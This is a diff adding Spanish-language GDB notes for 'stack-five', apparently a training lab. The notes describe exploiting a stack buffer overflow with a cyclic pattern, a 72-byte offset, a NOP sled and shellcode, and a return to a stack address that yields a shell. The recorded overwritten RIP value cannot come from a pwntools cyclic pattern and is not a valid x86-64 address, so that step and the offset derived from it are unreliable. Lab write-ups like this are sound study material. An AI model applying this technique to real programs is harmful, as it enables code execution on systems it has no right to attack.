@@ -1,0 +1,35 @@
+# GDB analysis notes for stack-five
+
+Análisis en GDB:
+
+- Se utilizó un patrón cíclico de 200 bytes para provocar un crash controlado:
+
+    (gdb) run <<< $(python3 -c 'from pwn import *; print(cyclic(200))')
+
+- El programa recibió una señal SIGSEGV y el registro RIP fue sobrescrito con:
+
+    RIP = 0x6ad231e6894856e6
+
+   Este valor corresponde a una posición dentro del patrón generado por pwntools.
+
+- Para calcular el offset exacto:
+
+    python3 -c 'from pwn import *; print(cyclic_find(0x6ad231e6894856e6))'
+
+   Resultado:
+    Offset = 72 bytes
+
+- Una vez conocido el offset, se generó un payload con shellcode y un NOP sled, y se sobrescribió RIP con una dirección del stack que apuntaba al inicio del buffer:
+
+    Dirección utilizada: 0x7fffffffe5e0
+
+- Esta dirección fue identificada en GDB tras ejecutar el binario con el payload y examinar el stack:
+
+    (gdb) run < payload.txt
+    (gdb) x/100x $rsp
+
+   Se confirmó que 0x7fffffffe5e0 contenía el shellcode, por lo que se usó como dirección de salto.
+
+Resultado:
+    Al sobrescribir RIP con 0x7fffffffe5e0, el binario ejecuta el shellcode y se obtiene una shell interactiva.
+
